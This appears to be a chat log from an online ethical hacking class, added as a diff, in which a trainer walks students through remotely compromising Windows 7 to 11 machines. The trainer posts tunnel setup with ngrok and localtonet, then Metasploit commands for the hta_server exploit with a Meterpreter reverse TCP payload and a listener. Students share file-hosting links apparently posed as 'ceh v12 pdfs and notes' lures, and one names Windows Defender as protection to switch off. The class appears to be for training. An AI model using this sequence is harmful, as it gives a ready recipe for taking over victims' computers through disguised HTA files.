@@ -1,0 +1,128 @@
+00:27:46	HS Trainer:	ngrok.com
+00:30:48	HS Trainer:	Practical 3:Exploiting Windows 7,8,10,11 OS using powershell vulnerability in wan level /remote level1. open firefox browser and create account in ngrok.com
+00:35:07	Akshay Bide:	1
+00:35:25	Javed P:	1
+00:37:15	Sai Charan Rudroju:	1
+00:38:49	Pranati Sethy:	1
+00:45:00	HS Trainer:	cd Downloadslssudo tar -xvf ngrok-v3-stable-linux-amd64.tgz
+00:49:32	Akshay Bide:	1
+00:49:35	G Shravan Kumar:	1
+00:49:39	Prem Aditya Dhulipala:	1
+00:49:39	Sai Charan Rudroju:	1
+00:49:41	Poojitha B:	1
+00:49:47	Javed P:	1
+00:51:16	HS Trainer:	sudo mousepad /home/kali/.config/ngrok/ngrok.yml
+00:59:44	HS Trainer:	tunnels:    vikas-01:        addr: 80        proto: tcp            vikas-02:        addr: 2222        proto: tcp
+01:01:11	sai karthik sastry guggilla:	1
+01:01:13	G Shravan Kumar:	1
+01:01:21	Javed P:	1
+01:01:24	Srividya Poshala:	1
+01:04:15	HS Trainer:	cd Downloads
+01:04:19	HS Trainer:	./ngrok start --all
+01:05:30	sai karthik sastry guggilla:	I got an issue
+01:06:05	Akshay Bide:	errors😞
+01:06:09	sai karthik sastry guggilla:	reconnecting failed to send authentication
+01:06:58	G Shravan Kumar:	error: you must add credit card or debit card
+01:07:35	sai karthik sastry guggilla:	me
+01:07:36	Akshay Bide:	1
+01:07:41	Javed P:	RROR:  failed to start tunnel: You must add a credit or debit card before you can use TCP endpoints on a free account
+01:08:05	G Shravan Kumar:	Error:  failed to start tunnel: You must add a credit or debit card before you can use TCP endpoints on a free account
+01:09:03	Srividya Poshala:	yes
+01:09:17	Prem Aditya Dhulipala:	yes
+01:09:19	Sai Charan Rudroju:	yes
+01:09:23	Jayesh Patil:	yes
+01:13:27	HS Trainer:	https://localtonet.com/documents
+01:16:43	HS Trainer:	https://localtonet.com/identity/account/register
+01:24:52	HS Trainer:	cd Downloads
+01:24:55	HS Trainer:	unzip localtonet-linux-x64.zip
+01:26:04	HS Trainer:	sudo chmod +x localtonet
+01:26:13	sai karthik sastry guggilla:	1
+01:26:26	Akshay Bide:	1
+01:27:23	sai karthik sastry guggilla:	yes
+01:29:20	HS Trainer:	./localtonet authtoken [authentication token]
+01:29:29	Akshay Bide:	1
+01:29:32	sai karthik sastry guggilla:	1
+01:33:35	HS Trainer:	sudo ifconfig lo
+01:37:47	Akshay Bide:	yes
+01:38:13	Akshay Bide:	wasted aah?
+01:39:10	HS Trainer:	Replying to "wasted aah?"
+
+what wasted ??
+01:39:27	Prem Aditya Dhulipala:	1
+01:39:27	Akshay Bide:	this app too i taught
+01:39:29	Mohammed Misbahuddin:	same issue
+01:39:31	Akshay Bide:	1
+01:39:49	sai karthik sastry guggilla:	1
+01:39:59	Mohammed Misbahuddin:	asking for update when i start
+01:43:33	HS Trainer:	search hta_server
+01:47:07	HS Trainer:	info exploit/windows/misc/hta_server
+01:49:07	HS Trainer:	use exploit/windows/misc/hta_server
+01:50:33	HS Trainer:	show targets
+01:51:57	HS Trainer:	set TARGET 1
+01:54:17	sai karthik sastry guggilla:	sir like show payloads
+01:54:20	HS Trainer:	set payload windows/x64/meterpreter/reverse_tcp
+01:54:46	sai karthik sastry guggilla:	k sir
+01:55:26	HS Trainer:	show options
+01:56:58	HS Trainer:	set SRVPORT 80
+01:59:59	HS Trainer:	set URIPATH ceh.hta
+02:01:36	sai karthik sastry guggilla:	in1.localto.net:3257
+02:01:42	sai karthik sastry guggilla:	mine
+02:01:42	Akshay Bide:	it is same but number is differnt
+02:03:14	HS Trainer:	set LHOST (localtonetdomainname)
+02:05:49	Akshay Bide:	1
+02:05:54	Prem Aditya Dhulipala:	1
+02:06:04	Sai Charan Rudroju:	1
+02:06:12	Mohammed Misbahuddin:	1
+02:09:59	Mohammed Misbahuddin:	yes
+02:12:15	HS Trainer:	Part 2:1. open third terminal and typesudo msfconsole
+02:13:10	HS Trainer:	use exploit/multi/handler
+02:14:59	HS Trainer:	set payload windows/x64/meterpreter/reverse_tcp
+02:16:00	HS Trainer:	show options
+02:17:51	HS Trainer:	set LHOST 127.0.0.1
+02:18:42	HS Trainer:	set LPORT 2222
+02:19:19	HS Trainer:	exploit
+02:20:51	Sai Charan Rudroju:	1
+02:20:52	sai karthik sastry guggilla:	1
+02:20:55	Akshay Bide:	1
+02:20:58	Prem Aditya Dhulipala:	1
+02:20:58	G Shravan Kumar:	1
+02:23:42	Akshay Bide:	yes
+02:23:42	Javed P:	yes
+02:23:46	sai karthik sastry guggilla:	yes sir
+02:25:13	sai karthik sastry guggilla:	sir we can use search to find the file
+02:25:15	Akshay Bide:	can we use locate to find this file?
+02:26:39	Javed P:	wget worked for me
+02:26:41	Mohammed Misbahuddin:	wget http://127.0.0.1/ceh.hta--2024-07-25 11:10:31--  http://127.0.0.1/ceh.htaConnecting to 127.0.0.1:80... connected.HTTP request sent, awaiting response... 200 OKLength: 7838 (7.7K) [application/hta]Saving to: ‘ceh.hta’ceh.hta                   100%[=====================================>]   7.65K  --.-KB/s    in 0s      2024-07-25 11:10:42 (967 MB/s) - ‘ceh.hta’ saved [7838/7838]
+02:28:07	Akshay Bide:	to download in home we use wget?
+02:28:07	HS Trainer:	wget http://127.0.0.1/ceh.hta
+02:29:21	sai karthik sastry guggilla:	yes sir
+02:29:21	Akshay Bide:	1
+02:29:25	Prem Aditya Dhulipala:	yes sir
+02:30:27	HS Trainer:	https://ufile.io/
+02:40:47	Akshay Bide:	open this link to download ceh v12 pdfs and notes https://ufile.io/6h94yz38
+02:40:51	sai karthik sastry guggilla:	https://ufile.io/9kcp7ahe
+02:40:51	Javed P:	https://ufile.io/z5unvtm0
+02:40:57	G Shravan Kumar:	https://ufile.io/4bot8klu
+02:41:08	Akshay Bide:	😂
+02:41:13	Mohammed Misbahuddin:	😈
+02:41:14	Prem Aditya Dhulipala:	https://ufile.io/gbsu4u16
+02:41:29	Akshay Bide:	nice warning
+02:47:33	Akshay Bide:	yes sir
+02:48:59	sai karthik sastry guggilla:	1
+02:49:06	Mohammed Misbahuddin:	I have done mistake in part 2 with payload do I have to it again the whole process
+02:53:00	Mohammed Misbahuddin:	https://ufile.io/tecqzzk1
+02:53:29	Javed P:	looks like no
+02:54:13	Javed P:	ok
+02:56:44	Akshay Bide:	sir how to check files from your laptop😁?
+02:57:51	Prem Aditya Dhulipala:	yes sir
+03:10:22	subhani shaik:	Apart from antivirus anything we need to disable it?
+03:10:49	Mohammed Misbahuddin:	windows defender
+03:14:16	subhani shaik:	Can we download the .hta file in our systems and will they get the access like you?
+03:14:30	subhani shaik:	Okay
+03:15:30	subhani shaik:	Thank you sir
+03:16:26	sai karthik sastry guggilla:	died
+03:17:00	Mohammed Misbahuddin:	yes 😢
+03:17:23	Akshay Bide:	gone😌
+03:17:33	sai karthik sastry guggilla:	good
+03:17:53	Akshay Bide:	it was superb enjoyment thank you so much sir
+03:18:09	Mohammed Misbahuddin:	i would be more interesting if you show us how to access the file
